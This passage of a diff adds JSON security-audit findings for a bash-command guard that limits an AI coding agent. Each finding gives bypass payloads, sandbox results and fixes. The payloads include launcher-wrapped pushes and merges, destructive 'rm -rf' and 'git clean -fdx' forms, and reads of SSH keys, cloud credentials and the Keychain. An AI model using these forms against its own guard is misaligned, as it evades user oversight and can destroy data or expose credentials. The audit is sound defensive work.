+      "observed_result": "Option-first forms and `security -i` -> allow; control without the global option -> deny (secrets). The hunter payload `security find-key` was not kept: whether that subcommand exists and returns secret material was not verified."
+    },
+    "remediation": {
+      "strategy": "Find the first non-option argument (skipping -p and its value) and match it; deny interactive mode and any reading subcommand.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "    if (name === 'security') {\n      const a = cmd.args;\n      if (a.some((x) => x === '-i')) return deny('secrets', 'Reading the Keychain isn\u2019t allowed.');\n      let i = 0;\n      while (i < a.length && a[i]?.startsWith('-')) i += a[i] === '-p' ? 2 : 1;\n      if (a[i] === undefined || /^(find-|dump-keychain|export)/.test(a[i]!))\n        return deny('secrets', 'Reading the Keychain isn\u2019t allowed.');\n    }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally. The item ACL condition also limits which secrets are readable without a prompt."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Disclosure of stored credentials such as code-host tokens to the agent."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Decision reproduced; the security(1) synopsis documents global options before the command."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/merge-detection-argv-substring",
+    "title": "Merge detection for APIs and GraphQL matches argv substrings, not the request",
+    "description": "The merge rule for `gh api` and HTTP clients looks for URL and mutation names in the literal argv. A GraphQL body read from a file (`-F query=@q.gql`, `curl -d @body.json`), the merge-queue mutation enqueuePullRequest, an upper-case host, GitLab's merge_requests/<iid>/merge endpoint, curl URL globbing and any HTTP client outside curl/wget/http/xh (node -e fetch) all pass. Merged: policy/rules/http-merge-url-match.",
+    "root_cause": "rules.ts:162-169 and 174-181 run case-sensitive regexes over joined argv (api.github.com, /pulls/\\d+/merge, three GitHub mutation names) and checkHttp is only reached for four client names (253); request bodies in files and other clients are invisible.",
+    "intended_behavior": "Plan s-policy row 'Merging, marking ready: every code host CLI, API and GraphQL form'.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 164,
+        "scope": "checkHostCli",
+        "description": "gh api: URL/mutation substring match; -F with @file hides the body."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 177,
+        "scope": "checkHttp",
+        "description": "Case-sensitive GitHub URL and /pulls/\\d+/merge only; no GitLab merge_requests path."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 253,
+        "scope": "checkBash",
+        "description": "Only curl/wget/http/xh reach checkHttp; node, python and others fall to ALLOW at 258."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 165,
+        "description": "Mutation list lacks enqueuePullRequest."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 168,
+        "description": "-f/-F fallback needs 'ready|merge' in argv text."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 177,
+        "description": "Case-sensitive URL regex, GitHub pulls path only."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 253,
+        "description": "Fixed list of four HTTP clients."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      },
+      {
+        "kind": "data_state",
+        "description": "Body-from-file forms need the agent to write the request file first, which the write rules allow inside the space or temp folders."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space trying to merge or enqueue a PR through the code host API.",
+      "payloads": [
+        "gh api graphql -F query=@q.gql",
+        "gh api graphql -f query='mutation{enqueuePullRequest(input:{pullRequestId:\"x\"}){clientMutationId}}'",
+        "curl https://api.github.com/graphql -d @body.json",
+        "curl -X PUT https://API.GITHUB.COM/repos/o/r/pulls/1/merge",
+        "curl -X PUT https://gitlab.com/api/v4/projects/1/merge_requests/4/merge",
+        "node -e \"fetch('https://api.github.com/repos/o/r/pulls/1/merge',{method:'PUT'})\""
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "gh api --help (gh 2.102.0) documents that -F values starting with @ are read from a file."
+      ],
+      "observed_result": "All payloads returned ALLOW while `curl -X PUT https://api.github.com/repos/o/r/pulls/1/merge` returned DENY merge. No request was sent (no network); effects rest on documented API and tool behaviour."
+    },
+    "remediation": {
+      "strategy": "A substring denylist cannot cover request bodies or arbitrary clients. Minimal fix: lower-case before matching, add GitLab and merge-queue patterns, refuse GraphQL/API bodies read from files or stdin, and refuse non-GET requests to code-host API hosts from any program not routed through Strukt's own tools.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const HOST_API = /(api\\.github\\.com|\\/api\\/v[34]\\/|\\/api\\/graphql|\\/graphql\\b)/i;\nconst MERGE_TEXT = /\\/(pulls|merge_requests)\\/\\d+\\/merge|mergePullRequest|enqueuePullRequest|markPullRequestReadyForReview|enablePullRequestAutoMerge/i;\nfunction refersToMerge(joined: string) {\n  return MERGE_TEXT.test(joined) || (HOST_API.test(joined) && /(^| )(-d|--data[^ ]*|-F|--field|-f|--input|-T)[ =]?@/.test(joined));\n}\n// use refersToMerge in checkHostCli (api) and checkHttp; additionally, in checkBash, for any command whose joined\n// argv matches HOST_API and that is not a known read-only client invocation, deny('merge', 'Code host API writes go through Strukt.')"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Lets an agent merge or enqueue a PR, which the plan reserves for the user; not executed against a host, and host-side rules may still apply."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Guard decisions reproduced; API names (enqueuePullRequest, GitLab merge endpoint, gh -F @file) are documented behaviour."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/name-dispatch-ignores-command-wrappers",
+    "title": "Command launchers hide git, host CLIs and HTTP clients from every rule",
+    "description": "checkBash picks rules by the basename of the simple command's name. When git, gh/glab or curl is started through a launcher (env, command, exec, nohup, timeout, xargs, find -exec), the name is the launcher, so the protected-push, force-push, rename, merge and push-before-checks rules never run.",
+    "root_cause": "rules.ts:207 derives `name` from cmd.name only and dispatches git (235), host CLI (249) and HTTP (253) checks on it; nothing unwraps launcher builtins/utilities whose arguments are the real program and its argv.",
+    "intended_behavior": "Plan s-policy (Refused table): pushing to protected branches, force pushes to shared branches, renaming the branch and merging are refused in every form an agent can run.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 207,
+        "scope": "checkBash",
+        "description": "name = basename(cmd.name), e.g. 'env' or 'xargs' for `env git push origin main`."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 235,
+        "scope": "checkBash",
+        "description": "git/host-CLI/HTTP checks (235, 249, 253) are skipped; loop ends in ALLOW at 258."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 207,
+        "description": "Dispatch uses only path.basename(cmd.name)."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 258,
+        "description": "Default decision is ALLOW when no rule matched."
+      },
+      {
+        "file": "packages/policy/src/bash.ts",
+        "line": 89,
+        "description": "Parser already special-cases `env` for unsets, but leaves name='env' and the wrapped program in args."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 554,
+        "description": "Plan row: pushing to protected branches, including force pushes to shared branches, is refused."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space whose commands pass through checkBash, trying to (or induced to) push to a protected branch, force-push a shared branch, rename the branch or merge a PR, which the policy reserves for the user.",
+      "payloads": [
+        "env git push origin main",
+        "command git push origin main",
+        "exec git push origin main",
+        "timeout 60 git push origin main",
+        "echo main | xargs git push origin",
+        "find . -maxdepth 0 -exec git push origin main \\;",
+        "env gh pr merge 1",
+        "env curl -X PUT https://api.github.com/repos/o/r/pulls/1/merge",
+        "env git branch -m y",
+        "env rm -rf /Users/me/proj",
+        "command rm -rf /Users/me/proj",
+        "sudo rm -rf /Users/me/proj",
+        "nohup rm -rf /Users/me/proj",
+        "xargs rm -rf <<< /Users/me/proj",
+        "find /Users/me -name x -exec rm {} +"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Controls in the same run: `git push origin main` -> DENY protected-push, `gh pr merge 1` -> DENY merge, `git branch -m y` -> DENY rename-branch.",
+        "Same root cause for file writes (merged from policy/rules/wrapper-commands-not-unwrapped): the six rm payloads were re-run by an independent verifier; decisions in agents/v-policy-fs/artifacts/results.json (group c2_wrappers); control `rm -rf /Users/me/proj` -> DENY writes-outside."
+      ],
+      "observed_result": "Every wrapped payload returned ALLOW while the unwrapped controls returned DENY (protected-push, merge, rename-branch). Each launcher runs its operand as the program with the remaining argv (standard POSIX/bash semantics), so the guarded action would run. The same holds for file-writing commands: wrapped `rm -rf /Users/me/proj` forms returned ALLOW while the plain form returned DENY writes-outside."
+    },
+    "remediation": {
+      "strategy": "Before dispatch, unwrap known launchers to the real program and argv and run the same checks on it; fail closed when the wrapped argv cannot be fully known (xargs/find -exec append or substitute arguments).",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const LAUNCHERS: Record<string, (a: (string | undefined)[]) => number> = {\n  env: (a) => a.findIndex((x) => x === undefined || (!x.startsWith('-') && !x.includes('='))),\n  command: (a) => a.findIndex((x) => x === undefined || !x.startsWith('-')),\n  exec: (a) => a.findIndex((x) => x === undefined || !x.startsWith('-')),\n  nohup: () => 0, time: () => 0, sudo: (a) => a.findIndex((x) => x === undefined || !x.startsWith('-')),\n  nice: (a) => a.findIndex((x) => x === undefined || !x.startsWith('-')),\n  timeout: (a) => a.findIndex((x) => x === undefined || !x.startsWith('-')) + 1,\n};\nconst GUARDED = (n: string) => n === 'git' || HOST_CLIS.has(n) || ['curl', 'wget', 'http', 'xh'].includes(n);\n// in checkBash, replace line 207:\nlet name = cmd.name ? path.basename(cmd.name) : undefined;\nlet args = cmd.args;\nwhile (name && LAUNCHERS[name]) {\n  const i = LAUNCHERS[name]!(args);\n  if (i < 0 || i >= args.length) break;\n  if (args[i] === undefined) return deny('obfuscation', 'A program started at runtime can\u2019t be checked.');\n  name = path.basename(args[i]!); args = args.slice(i + 1);\n}\nif ((name === 'xargs' || name === 'find') && args.some((a) => a !== undefined && GUARDED(path.basename(a))))\n  return deny('obfuscation', 'git, code-host CLIs and HTTP clients can\u2019t be started through xargs or find -exec.');\nconst c = { ...cmd, name, args }; // use `c` for the git, host-CLI and HTTP checks below"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Fully defeats the push/merge/rename rules for any command by prefixing a launcher; consequences are a push to main, a force push over a teammate's branch or a merged PR, limited to repos the user's credentials reach and to whatever host-side branch protection does not stop."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Guard decisions reproduced in the sandbox for every payload; launcher semantics are standard shell behaviour and need no environment fact."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/push-plumbing-subcommands-unchecked",
+    "title": "Ref updates by commands other than `git push` are not checked",
+    "description": "The protected-push rule only parses `git push`. `git send-pack <url> feat-x:refs/heads/main`, `git subtree push ... origin main` and a REST ref update through `gh api -X PATCH repos/o/r/git/refs/heads/main` update protected remote branches with no check.",
+    "root_cause": "checkGit acts only when sub === 'push' (rules.ts:122), and checkHostCli (157-172) only looks for merge/ready words, so other ways to write a remote ref are allowed by default.",
+    "intended_behavior": "Plan s-policy: pushing to protected branches is refused, including refspec tricks.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 122,
+        "scope": "checkGit",
+        "description": "Only 'push' is checked; send-pack/subtree/http-push fall through."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 162,
+        "scope": "checkHostCli",
+        "description": "gh api calls checked only for merge/ready patterns."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 258,
+        "scope": "checkBash",
+        "description": "ALLOW."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 122,
+        "description": "Push rule keyed on sub === 'push'."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 164,
+        "description": "api check matches merge/ready only."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      },
+      {
+        "kind": "third_party_dependency",
+        "description": "gh api ref updates go to the code host; host-side branch protection, if configured, may still refuse them."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space whose commands pass through checkBash, trying to (or induced to) push to a protected branch, force-push a shared branch, rename the branch or merge a PR, which the policy reserves for the user.",
+      "payloads": [
+        "git send-pack git@github.com:o/r.git feat-x:refs/heads/main",
+        "git subtree push --prefix=lib origin main",
+        "gh api -X PATCH repos/o/r/git/refs/heads/main -f sha=0123abc -F force=true"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Real git 2.50.1 behaviour was checked offline against a local bare remote fixture; per-command remote ref changes are in agents/v-policy-git/artifacts/gitsem.out. The fixture ran send-pack against the local bare remote path."
+      ],
+      "observed_result": "All three returned ALLOW. In the fixture `git send-pack <remote> feat-x:refs/heads/main` advanced the remote's main. git subtree push and the GitHub 'update a reference' REST call were not executed (subtree needs a prefix fixture; the REST call needs the network) and rest on documented behaviour."
+    },
+    "remediation": {
+      "strategy": "Treat send-pack, http-push and `subtree push` like push (or refuse them), and refuse code-host API writes to git refs.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "// checkGit\nif (sub === 'send-pack' || sub === 'http-push' || (sub === 'subtree' && words[0] === 'push'))\n  return deny('protected-push', `git ${sub} isn\u2019t allowed; use git push.`);\n// checkHostCli, inside words[0] === 'api'\nif (/\\/git\\/refs\\b/.test(joined) && (/(^| )(-X|--method) *(PATCH|POST|PUT|DELETE)/i.test(joined) || words.some((w) => /^-[fF]$|^--(raw-)?field$/.test(w))))\n  return deny('protected-push', 'Changing branches through the code host API isn\u2019t allowed.');"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "send-pack update of main demonstrated locally; it bypasses the rule completely, but these commands are less common and the API path may meet host-side protection."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "medium",
+      "reason": "send-pack effect reproduced; subtree and REST forms are documented behaviour not executed offline."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/read-only-mode-denylist",
+    "title": "Read-only modes block only listed write commands and a fixed git subcommand list",
+    "description": "In planning, ask, review and home modes the guard denies only when a write target is found (redirects, the 11 WRITE_COMMANDS, sed -i) or the git subcommand is in a fixed list. Commands that change the working tree or repo outside that list are allowed: `git add -A`, `git clean -fdx` (deletes untracked and ignored files), `git restore .`, `git pull`, `npm install`, and interpreter one-liners that write files.",
+    "root_cause": "Read-only enforcement is a denylist (READ_ONLY_MODES check on detected write targets plus the git regex at rules.ts:240) instead of an allowlist of read-only commands.",
+    "intended_behavior": "Plan s-policy modes: planning (only notes writable), ask (read-only), review (read-only in the review checkout), home (no file edits).",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 220,
+        "scope": "checkBash",
+        "description": "Read-only deny applies only to detected write targets."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 240,
+        "scope": "checkBash",
+        "description": "git read-only list omits add, clean, restore, pull, rm, mv, worktree, gc and others."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 33,
+        "description": "READ_ONLY_MODES = ['planning', 'ask', 'review', 'home']."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 240,
+        "description": "Fixed git subcommand regex."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 568,
+        "description": "Mode definitions: read-only / only notes writable / no file edits."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The session runs in planning, ask, review or home mode."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent in a read-only review or ask session changes or deletes files in the checkout.",
+      "payloads": [
+        "git clean -fdx",
+        "git add -A",
+        "git restore .",
+        "git pull",
+        "npm install",
+        "python3 -c \"open('x','w').write('y')\"",
+        "git commit -m x"
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c8_read_only (modes ask, review, planning, home) against controls `git commit -m x` and `touch a` in ask mode.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "All six payloads -> allow in read-only modes; controls `git commit -m x` and `touch a` in ask mode -> deny (read-only-mode)."
+    },
+    "remediation": {
+      "strategy": "In read-only modes allow only a list of known read-only commands and git subcommands (status, log, diff, show, grep, blame, ls-files, rev-parse...) and deny everything else.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const READ_ONLY_GIT = /^(status|log|diff|show|grep|blame|ls-files|ls-tree|rev-parse|describe|shortlog|cat-file|for-each-ref|reflog|branch|tag|remote|config)$/;\n// in checkBash, for git in READ_ONLY_MODES:\n        if (!sub || !READ_ONLY_GIT.test(sub) || (sub === 'branch' || sub === 'tag' || sub === 'config') && words.length > 0)\n          return deny('read-only-mode', `This session is read-only (${ctx.mode} mode).`);"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "Changes stay inside the session checkout (or its dependencies) and are recoverable in most cases, but `git clean -fdx` can delete untracked work."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Reproduced in each read-only mode with paired deny controls."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/release-glob-too-narrow",
+    "title": "Protected 'release*' matches only release, release/... and release-...",
+    "description": "The plan protects release* branches. isProtected only matches 'release' followed by '/', '-' or end of name, so release_2026, release2026, release.1, releases/1.2 and web/release_1 are pushable.",
+    "root_cause": "rules.ts:43-44 use /release([/-]|$)/ instead of a prefix match on the leaf.",
+    "intended_behavior": "Plan s-policy row: main/master/develop/staging/release*/production (also under app prefixes) are protected.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 136,
+        "scope": "checkGit",
+        "description": "Destination passed to isProtected."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 43,
+        "scope": "isProtected",
+        "description": "Regexes require '/', '-' or end after 'release'."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 43,
+        "description": "/^release([/-]|$)/"
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 44,
+        "description": "/(^|\\/)release([/-]|$)/"
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 554,
+        "description": "Plan names release* as protected."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      },
+      {
+        "kind": "data_state",
+        "description": "The project must use release branch names outside release, release/x and release-x (for example release_x or releases/x)."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space whose commands pass through checkBash, trying to (or induced to) push to a protected branch, force-push a shared branch, rename the branch or merge a PR, which the policy reserves for the user.",
+      "payloads": [
+        "git push origin release_2026",
+        "git push origin releases/1.2",
+        "git push origin release2026",
+        "git push origin web/release_1"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Real git 2.50.1 behaviour was checked offline against a local bare remote fixture; per-command remote ref changes are in agents/v-policy-git/artifacts/gitsem.out."
+      ],
+      "observed_result": "All four returned ALLOW while `git push origin release-1` returned DENY protected-push; the real-git fixture created release_2026 on the remote."
+    },
+    "remediation": {
+      "strategy": "Match any path segment that starts with 'release'.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "// replace lines 43-44\n/(^|\\/)release[^/]*(\\/|$)/.test(name)"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "Only affects projects whose release branches use other separators; a release branch can still be pushed only with the agent's normal push rights and no force bypass."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Direct regex behaviour, reproduced."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/rename-only-via-git-branch-flags",
+    "title": "Branch rename is only refused for `git branch -m/-M/--move/-c/-C/--copy`",
+    "description": "The space's branch can be renamed locally with update-ref plus symbolic-ref, or on the code host with the REST rename endpoint, and the guard allows both.",
+    "root_cause": "rules.ts:117 is the only rename check and it requires sub === 'branch' with an exact move/copy flag.",
+    "intended_behavior": "Plan s-policy row 'Renaming the branch: Any rename'.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 117,
+        "scope": "checkGit",
+        "description": "Only `git branch` move/copy flags are refused."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 117,
+        "description": "Exact rename-flag list on sub === 'branch'."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 556,
+        "description": "Plan: any rename is refused."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space that renames the branch Strukt tracks, breaking the space-to-branch link.",
+      "payloads": [
+        "git update-ref refs/heads/y HEAD && git symbolic-ref HEAD refs/heads/y && git update-ref -d refs/heads/feat-x",
+        "gh api -X POST repos/o/r/branches/feat-x/rename -f new_name=y"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Real git 2.50.1 behaviour was checked offline against a local bare remote fixture; per-command remote ref changes are in agents/v-policy-git/artifacts/gitsem.out."
+      ],
+      "observed_result": "Both returned ALLOW. In the fixture the update-ref sequence left the worktree on branch y with feat-x gone (the same end state as `git branch -m y`). The REST rename was not executed (needs network)."
+    },
+    "remediation": {
+      "strategy": "Refuse update-ref/symbolic-ref that touch HEAD or the space's branch, and code-host branch rename calls.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "if ((sub === 'update-ref' || sub === 'symbolic-ref') && words.some((w) => w === 'HEAD' || w.replace(/^refs\\/heads\\//, '') === ctx.branch))\n  return deny('rename-branch', \"Renaming the branch isn't allowed; the space's branch is tracked by Strukt.\");\n// checkHostCli api: if (/\\/branches\\/[^ ]+\\/rename\\b/.test(joined)) return deny('rename-branch', ...);"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "Breaks Strukt's tracking of the space; no data or protected-branch impact."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Local effect reproduced; REST form is documented behaviour."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/secret-path-lexical-argv-match",
+    "title": "Secret-path rule matches only literal argument strings, missing input redirects, variables, directory forms, globs and cd",
+    "description": "SECRET_PATHS is tested only against args that are fully literal. `cat $HOME/.ssh/id_rsa` (arg is runtime-built, so skipped), `cat < ~/.ssh/id_rsa` (input redirects are never collected), `tar -cf /tmp/k.tar ~/.ssh` (the .ssh regex needs a trailing slash), `cd ~/.ssh && cat id_rsa`, and glob forms such as `cat ~/.ss?/id_rsa` or `cat ~/.aws/credential*` are all allowed while `cat ~/.ssh/id_rsa` is denied.",
+    "root_cause": "rules.ts:232 applies the regexes to `a && ...` literal args only (undefined args pass), ignores `<` redirects (bash.ts collectRedirect drops them), uses `\\.ssh\\/` that requires a trailing slash, and does not track cwd or globbing.",
+    "intended_behavior": "Plan s-policy refuses reading SSH keys and cloud credentials in any form.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
